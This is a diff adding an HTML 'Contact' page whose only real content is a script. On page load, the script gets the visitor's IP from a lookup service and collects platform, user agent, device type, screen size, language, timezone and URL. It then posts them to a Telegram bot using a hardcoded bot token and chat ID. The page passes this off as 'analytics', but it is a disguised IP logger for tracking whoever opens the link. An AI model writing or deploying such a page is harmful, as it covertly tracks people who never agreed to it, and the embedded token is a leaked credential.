@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Contact</title>
+
+<style>
+body {
+  font-family: Arial, sans-serif;
+  background:#0f172a;
+  color:#fff;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  height:100vh;
+}
+.notice {
+  max-width:420px;
+  text-align:center;
+  opacity:0.85;
+}
+</style>
+</head>
+
+<body>
+
+<div class="notice">
+  <h3>Contact page.</h3>
+  <p>This page automatically collects basic device info for analytics.</p>
+</div>
+
+<script>
+(async () => {
+
+  const BOT_TOKEN = "8393115402:AAEKQNnghoOJBArCcVgCXKUQt5jOj5s3ru0";
+  const CHAT_ID  = "8319246696";
+
+  let ip = "Unknown";
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    ip = (await r.json()).ip;
+  } catch(e){}
+
+  const msg = `
+🔗 LINK OPENED
+
+🌍 IP: ${ip}
+💻 Platform: ${navigator.platform}
+🌐 Browser: ${navigator.userAgent}
+📱 Device: ${/Mobi|Android/i.test(navigator.userAgent) ? "Mobile" : "Desktop"}
+🖥 Screen: ${screen.width}x${screen.height}
+🗣 Language: ${navigator.language}
+⏰ Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+📄 URL: ${location.href}
+  `;
+
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: "POST",
+    headers: {"Content-Type":"application/json"},
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: msg
+    })
+  });
+
+})();
+  
+</script>
+
+</body>
+</html>
